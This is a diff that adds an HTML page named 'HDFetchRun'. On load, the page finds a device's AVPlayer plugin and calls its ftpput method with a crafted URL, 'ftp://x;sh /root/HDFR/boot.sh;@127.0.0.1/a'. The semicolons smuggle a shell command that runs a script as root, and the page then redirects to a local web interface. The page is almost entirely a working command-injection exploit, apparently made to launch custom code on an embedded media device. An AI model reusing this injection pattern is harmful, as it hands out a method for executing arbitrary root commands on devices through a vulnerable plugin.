@@ -1,0 +1,33 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>HDFetchRun</title></head>
+<body><pre id="s">starting HDFetchRun...</pre>
+<script>
+(function () {
+  var out = document.getElementById("s");
+  var tries = 0, fired = false;
+  function bridge() {
+    var A = null;
+    try {
+      A = (typeof AVPlayer !== "undefined") ? AVPlayer :
+          (window.AVPlayer ? window.AVPlayer :
+          (window.top && window.top.AVPlayer ? window.top.AVPlayer : null));
+    } catch (x) {}
+    return A;
+  }
+  function go() {
+    var A = bridge();
+    if (!A) { if (tries++ < 40) setTimeout(go, 250); return; }
+    if (!fired) {
+      fired = true;
+      try {
+        var p = new A();
+        var r = p.Ag_utility_ftpput("ftp://x;sh /root/HDFR/boot.sh;@127.0.0.1/a", "/tmp/hdfr-boot.txt");
+        out.textContent = "boot " + r;
+      } catch (x) { out.textContent = "boot err " + x; }
+    }
+    setTimeout(function () { location.replace("http://127.0.0.1:8080/ui/"); }, 6000);
+  }
+  go();
+})();
+</script>
+</body></html>
